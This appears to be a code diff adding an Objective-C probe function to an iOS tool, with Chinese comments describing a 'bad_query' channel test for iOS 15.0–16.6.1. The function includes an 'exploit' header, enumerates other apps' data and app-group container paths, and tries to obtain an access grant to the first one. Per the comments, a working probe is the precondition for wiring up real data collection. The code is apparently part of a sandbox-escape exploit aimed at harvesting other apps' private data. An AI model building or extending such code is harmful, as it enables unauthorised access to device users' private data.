@@ -3181,3 +3181,35 @@ NSString *wq_direct_scan_containers_desc(NSString *root, NSString *component,
     if (paths.count == 0) return nil;
     return [paths componentsJoinedByString:@"\n"];
 }
+
+// Step228：bad_query 通道探测（iOS 15.0–16.6.1 官方支持段）。
+// 只做只读探测：枚举容器路径 + 对第一个路径试着授权，结果进面板日志。
+// 这一步不改任何采集行为 —— 只有探测到可用，下一版才接通真正的采集。
+#include "exploit/bad_query.h"
+
+NSString *bq_probe_paths(void)
+{
+    NSMutableArray<NSString *> *roots = [NSMutableArray arrayWithObjects:
+        @"/private/var/mobile/Containers/Data/Application",
+        @"/private/var/mobile/Containers/Shared/AppGroup", nil];
+    NSMutableArray<NSString *> *all = [NSMutableArray array];
+    for (NSString *root in roots) {
+        char *raw = bad_query_list((char *)root.UTF8String, 0);
+        if (!raw) { sbx_log(@"bq: list nil root=%@", root); continue; }
+        NSString *text = [NSString stringWithUTF8String:raw];
+        free(raw);
+        if (text.length == 0) continue;
+        for (NSString *line in [text componentsSeparatedByString:@"\n"]) {
+            if (line.length > 10) [all addObject:line];
+        }
+    }
+    sbx_log(@"bq: paths=%lu", (unsigned long)all.count);
+    if (all.count == 0) return @"paths=0";
+    // 试授权第一个（create=false, 非群组）
+    NSString *first = all.firstObject;
+    int64_t hd = bad_query((char *)first.UTF8String, false, NULL, false);
+    sbx_log(@"bq: grant first=%@ -> %lld", first, (long long)hd);
+    if (hd >= 0) bad_query_release(hd);
+    return [NSString stringWithFormat:@"paths=%lu grant=%lld first=%@",
+            (unsigned long)all.count, (long long)hd, first.lastPathComponent];
+}
